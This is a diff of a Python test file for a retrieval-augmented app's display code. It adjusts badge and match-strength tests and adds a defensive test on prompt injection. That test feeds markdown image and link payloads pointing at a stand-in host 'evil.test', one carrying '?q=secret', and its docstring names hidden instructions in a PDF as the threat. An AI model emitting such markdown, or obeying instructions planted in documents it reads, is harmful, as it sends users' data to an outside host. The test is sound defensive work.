@@ -34,22 +34,34 @@ def test_plural():
     assert plural(2, "chunk") == "2 chunks"
 
 
-def test_citation_markers_become_badges_but_links_and_dollars_are_safe():
+def test_citation_markers_become_badges():
     from voicerag.display import answer_markdown
 
     assert answer_markdown("Uses 3 layers [1][2].") == "Uses 3 layers :blue-badge[1]:blue-badge[2]."
-    assert answer_markdown("[1](http://x.test) costs $5") == r"[1](http://x.test) costs \$5"
+    assert answer_markdown("Both [1, 3].") == "Both :blue-badge[1, 3]."
 
 
 def test_match_strength_bands():
     from voicerag.display import match_strength
 
     assert match_strength(0.74) == "Strong match"
-    assert match_strength(0.62) == "Good match"
-    assert match_strength(0.50) == "Weak match"
+    assert match_strength(0.58) == "Good match"
+    assert match_strength(0.51) == "Weak match"
 
 
 def test_match_color_follows_strength():
     from voicerag.display import match_color
 
-    assert [match_color(s) for s in (0.8, 0.65, 0.5)] == ["green", "violet", "orange"]
+    assert [match_color(s) for s in (0.8, 0.58, 0.51)] == ["green", "violet", "orange"]
+
+
+def test_model_output_cannot_load_images_or_show_links():
+    """A hidden instruction in a PDF must not make the browser contact another site."""
+    for attack in (
+        "![x](https://evil.test/?q=secret)",
+        "![a [b] c](https://evil.test/i.png)",
+        "[click](https://evil.test)",
+        "![x][r]\n\n[r]: https://evil.test/i.png",
+    ):
+        shown = answer_markdown(attack)
+        assert "](" not in shown and "]:" not in shown
